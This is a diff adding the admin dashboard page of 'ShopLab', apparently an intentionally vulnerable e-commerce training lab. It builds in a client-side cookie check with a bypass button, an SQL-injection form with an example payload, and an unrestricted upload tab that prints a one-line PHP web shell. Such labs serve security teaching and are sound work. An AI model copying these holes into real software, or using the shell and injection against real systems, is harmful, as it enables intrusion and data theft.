@@ -1,0 +1,128 @@
+<!DOCTYPE html><html><head><meta charset=utf-8><meta name="viewport" content="width=device-width,initial-scale=1"><title>Admin Dashboard — ShopLab</title>
+<link rel=stylesheet href=css/style.css></head>
+<body>
+<div id="site-header"></div>
+<div class="dash"><div class="side" id="side"></div><div class="content" id="content"></div></div>
+<div id="site-footer"></div>
+<script src=js/app.js></script>
+<script>
+const TAB=new URLSearchParams(location.search).get('tab')||'overview';
+function side(){ document.getElementById('side').innerHTML=`
+  <div class="uhead"><div class="av">A</div><b>Admin Panel</b><small>ShopLab Control</small></div>
+  <a href="admin.html?tab=overview" class="${TAB==='overview'?'active':''}">📊 Overview</a>
+  <a href="admin.html?tab=users" class="${TAB==='users'?'active':''}">👥 Users</a>
+  <a href="admin.html?tab=orders" class="${TAB==='orders'?'active':''}">📦 Orders</a>
+  <a href="admin.html?tab=add" class="${TAB==='add'?'active':''}">➕ Add Product</a>
+  <a href="admin.html?tab=upload" class="${TAB==='upload'?'active':''}">📷 File Upload</a>
+  <hr style="border:none;border-top:1px solid var(--line);margin:8px 0"><a href="index.html">← Back to store</a>`; }
+async function load(){
+  renderHeader('admin.html'); renderFooter();
+  const isAdm=/role=admin/.test(document.cookie);
+  if(!isAdm){ side();
+    document.getElementById('content').innerHTML=`
+      <h2>🔒 Access Restricted</h2>
+      <p style="color:var(--muted);margin:10px 0 16px">This page checks a cookie <code>role=admin</code> — which you can set yourself. This is broken access control: the server trusts a client-controlled value instead of verifying your session.</p>
+      <button class="btn btn-orange btn-lg" onclick="document.cookie='role=admin';location.reload()">🔓 Bypass: set admin cookie</button>
+      <p style="margin-top:16px;font-size:13px;color:var(--muted);max-width:480px;line-height:1.6">In a secure app, the PHP backend would verify a server-side session token to confirm admin status. Here it reads <code>$_COOKIE['role']</code> directly.</p>`;
+    return; }
+  side();
+  if(TAB==='overview') overview();
+  else if(TAB==='users') usersTab();
+  else if(TAB==='orders') ordersTab();
+  else if(TAB==='add') addTab();
+  else if(TAB==='upload') uploadTab();
+}
+async function overview(){
+  const us=await (await fetch(PHP+'/admin.php?action=users')).json().catch(()=>[]);
+  const ps=await (await fetch(API+'/products')).json().catch(()=>[]);
+  const os=await (await fetch(PHP+'/admin.php?action=orders')).json().catch(()=>[]);
+  const rev=ps.length?ps.reduce((a,p)=>a+ +p.price,0):0;
+  document.getElementById('content').innerHTML=`
+    <h2 style="margin-bottom:16px">📊 Overview</h2>
+    <div class="kvs">
+      <div class="kv"><span class="ic">👥</span><div class="v">${us.length||0}</div><div class="l">Registered Users</div></div>
+      <div class="kv"><span class="ic">📦</span><div class="v">${ps.length}</div><div class="l">Products</div></div>
+      <div class="kv"><span class="ic">🧾</span><div class="v">${os.length||0}</div><div class="l">Orders</div></div>
+    </div>
+    <div class="charts">
+      <div class="chart-card"><h3>📈 Weekly Sales (simulated)</h3><div id="salesChart"></div>
+        <div class="legend"><i style="background:#ff9900"></i>Revenue (₹)</div></div>
+      <div class="chart-card"><h3>🍩 Order Status</h3><div id="donut"></div><div class="legend" id="donutLeg"></div></div>
+    </div>
+    <div class="chart-card" style="margin-bottom:14px"><h3>🏆 Top Products by Price</h3><div id="barChart"></div></div>`;
+  drawSales(); drawBar(ps); drawDonut(os);
+}
+function drawSales(){
+  // simulated 7-day data
+  const data=[120,180,90,260,210,340,290];
+  const w=560,h=200,pad=30; const max=Math.max(...data);
+  const pts=data.map((v,i)=>[pad+i*((w-pad*2)/(data.length-1)), h-pad-(v/max)*(h-pad*2)]);
+  const path=pts.map((pt,i)=>(i?'L':'M')+pt[0].toFixed(1)+' '+pt[1].toFixed(1)).join(' ');
+  const area=`${path} L ${pts[pts.length-1][0]} ${h-pad} L ${pts[0][0]} ${h-pad} Z`;
+  const days=['Mon','Tue','Wed','Thu','Fri','Sat','Sun'];
+  document.getElementById('salesChart').innerHTML=`<svg viewBox="0 0 ${w} ${h}">
+    ${[0,1,2,3,4].map(i=>`<line x1="${pad}" y1="${pad+(i*(h-pad*2)/4)}" x2="${w-pad}" y2="${pad+(i*(h-pad*2)/4)}" stroke="var(--line)" stroke-width="1"/>`).join('')}
+    <path d="${area}" fill="rgba(255,153,0,.15)"/><path d="${path}" fill="none" stroke="#ff9900" stroke-width="2.5"/>
+    ${pts.map((pt,i)=>`<circle cx="${pt[0]}" cy="${pt[1]}" r="4" fill="#ff9900"/><text x="${pt[0]}" y="${h-pad+14}" font-size="10" text-anchor="middle" fill="var(--muted)">${days[i]}</text>`).join('')}
+  </svg>`;
+}
+function drawBar(ps){
+  const top=ps.slice().sort((a,b)=>b.price-a.price).slice(0,5);
+  const w=560,h=180,pad=34; const max=Math.max(...top.map(p=>+p.price));
+  const bw=(w-pad*2)/top.length;
+  document.getElementById('barChart').innerHTML=`<svg viewBox="0 0 ${w} ${h}">
+    ${top.map((p,i)=>{ const bh=(+p.price/max)*(h-pad*2); const x=pad+i*bw;
+      return `<rect x="${x+8}" y="${h-pad-bh}" width="${bw-16}" height="${bh}" rx="5" fill="url(#g)"/><text x="${x+bw/2}" y="${h-pad-bh-4}" font-size="10" text-anchor="middle" fill="var(--price)">₹${p.price}</text><text x="${x+bw/2}" y="${h-pad+14}" font-size="9" text-anchor="middle" fill="var(--muted)">${p.name.split(' ')[0]}</text>`; }).join('')}
+    <defs><linearGradient id="g" x1="0" y1="0" x2="0" y2="1"><stop offset="0" stop-color="#ff9900"/><stop offset="1" stop-color="#ff5e62"/></linearGradient></defs></svg>`;
+}
+function drawDonut(os){
+  const counts={Processing:0,Delivered:0,Shipped:0};
+  os.forEach(o=>counts[o.status]=(counts[o.status]||0)+1);
+  // ensure some visible segments for the lab
+  if(!os.length) Object.assign(counts,{Processing:3,Delivered:5,Shipped:2});
+  const total=Object.values(counts).reduce((a,b)=>a+b,0);
+  const colors={Processing:'#ff9900',Delivered:'#067d62',Shipped:'#0073e6'};
+  let acc=0,R=52,cx=70,cy=70;
+  const segs=Object.entries(counts).map(([k,v])=>{ const frac=v/total; const a0=acc*Math.PI*2- Math.PI/2, a1=(acc+frac)*Math.PI*2- Math.PI/2; acc+=frac;
+    const x1=cx+R*Math.cos(a0),y1=cy+R*Math.sin(a0),x2=cx+R*Math.cos(a1),y2=cy+R*Math.sin(a1); const large=frac>0.5?1:0;
+    return `<path d="M ${x1} ${y1} A ${R} ${R} 0 ${large} 1 ${x2} ${y2}" fill="none" stroke="${colors[k]}" stroke-width="20"/>`; }).join('');
+  document.getElementById('donut').innerHTML=`<svg viewBox="0 0 140 140"><circle cx="70" cy="70" r="52" fill="none" stroke="var(--line)" stroke-width="20"/>${segs}<text x="70" y="74" font-size="16" font-weight="800" text-anchor="middle" fill="var(--text)">${total}</text></svg>`;
+  document.getElementById('donutLeg').innerHTML=Object.entries(counts).map(([k,v])=>`<span><i style="background:${colors[k]}"></i>${k} (${v})</span>`).join('');
+}
+async function usersTab(){
+  const us=await (await fetch(PHP+'/admin.php?action=users')).json().catch(()=>[]);
+  document.getElementById('content').innerHTML=`<h2 style="margin-bottom:16px">👥 All Users</h2>
+    <table><tr><th>ID</th><th>Username</th><th>Email</th><th>Role</th></tr>
+    ${us.length?us.map(u=>`<tr><td>${u.id}</td><td><b>${u.username}</b></td><td>${u.email}</td><td><span class="tag ${u.role==='admin'?'orange':'blue'}">${u.role}</span></td></tr>`).join(''):'<tr><td colspan=4>No data (access denied).</td></tr>'}</table>`;
+}
+async function ordersTab(){
+  const os=await (await fetch(PHP+'/admin.php?action=orders')).json().catch(()=>[]);
+  document.getElementById('content').innerHTML=`<h2 style="margin-bottom:16px">📦 All Orders</h2>
+    <table><tr><th>Order</th><th>User</th><th>Total</th><th>Status</th><th>Ship to</th></tr>
+    ${os.length?os.map(o=>`<tr><td>#${o.id}</td><td>User ${o.user_id}</td><td>₹${o.total}</td><td><span class="tag ${o.status==='Delivered'?'green':'orange'}">${o.status}</span></td><td>${o.address}</td></tr>`).join(''):'<tr><td colspan=5>No orders.</td></tr>'}</table>`;
+}
+function addTab(){
+  document.getElementById('content').innerHTML=`<h2 style="margin-bottom:6px">➕ Add Product <span class="tag orange">SQLi vulnerable</span></h2>
+    <p style="color:var(--muted);margin-bottom:16px;font-size:13px">This form concatenates input into the SQL statement. Try injecting SQL in the name field (e.g. <code>x', 'desc', 1, 1); --</code>).</p>
+    <form onsubmit="addP(event)" style="max-width:520px">
+      <div class="field"><label>Name</label><input name=name required></div>
+      <div class="field"><label>Description</label><input name=description></div>
+      <div class="row2"><div class="field"><label>Price</label><input name=price type=number step=0.01 required></div>
+      <div class="field"><label>Category ID</label><input name=category_id type=number value=1 required></div></div>
+      <button class="btn btn-orange btn-lg">Add Product</button>
+    </form><div id="pmsg" style="margin-top:12px;color:var(--green);font-weight:600"></div>`;
+}
+async function addP(e){ e.preventDefault(); const f=e.target;
+  const body=new URLSearchParams({name:f.name.value,description:f.description.value,price:f.price.value,category_id:f.category_id.value});
+  const r=await (await fetch(PHP+'/admin.php?action=addproduct',{method:'POST',body:body})).text();
+  document.getElementById('pmsg').textContent='Server response: '+r; f.reset(); }
+function uploadTab(){
+  document.getElementById('content').innerHTML=`<h2 style="margin-bottom:6px">📷 File Upload Center <span class="tag red">VULNERABLE</span></h2>
+    <p style="color:var(--muted);margin-bottom:14px;font-size:13px">Accepts any file type with no validation. Upload a <code>.php</code> web shell, then execute it at <code>${HERE}uploads/yourfile.php?c=whoami</code>.</p>
+    <iframe src="php/upload.php" style="width:100%;height:260px;border:1px solid var(--line);border-radius:12px"></iframe>
+    <h3 style="margin-top:18px">Quick web shell</h3>
+    <p style="font-size:13px;color:var(--muted);margin-bottom:8px">Save this as <code>shell.php</code> and upload it above:</p>
+    <pre style="background:#161b22;color:#7ee787;padding:14px;border-radius:10px">&lt;?php system($_GET['c']); ?&gt;</pre>`;
+}
+load();
+</script></body></html>
